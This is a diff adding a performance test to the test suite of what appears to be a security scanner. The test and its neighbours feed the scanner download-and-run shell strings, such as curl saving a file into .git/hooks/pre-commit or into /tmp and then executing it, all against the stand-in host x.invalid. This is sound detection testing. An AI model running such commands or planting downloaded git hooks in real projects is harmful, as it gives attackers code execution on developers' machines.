@@ -200,6 +200,14 @@ test("tens of thousands of commands that each save and run a file", async () => 
   assert.ok(Date.now() - start < 15_000);
 });
 
+test("tens of thousands of downloads that are saved as git hooks", async () => {
+  const start = Date.now();
+  const { findings, unread } = await js(HEAD + times(24_000, (i) => `cp.execSync("curl -o r${i}/.git/hooks/pre-commit https://x.invalid/a");`));
+  assert.deepEqual(unread, []);
+  assert.deepEqual([...new Set(findings.map((f) => f.title))], ["Saves a download as a git hook"]);
+  assert.ok(Date.now() - start < 15_000);
+});
+
 test("a file name is only a run when a command starts it", () => {
   const ran = (after: string, name = "a.sh") => readShell(`curl -o /tmp/${name} https://x.invalid/a${after}`).some((s) => s.kind === "download-and-run");
   for (const after of ["; sh a.sh", " && /tmp/a.sh", " && chmod +x /tmp/a.sh", "; ls a.sh; bash -x '/tmp/a.sh'", " && sudo A.SH", `; ls${" a.sh".repeat(40)}; sh a.sh`]) assert.equal(ran(after), true, after);
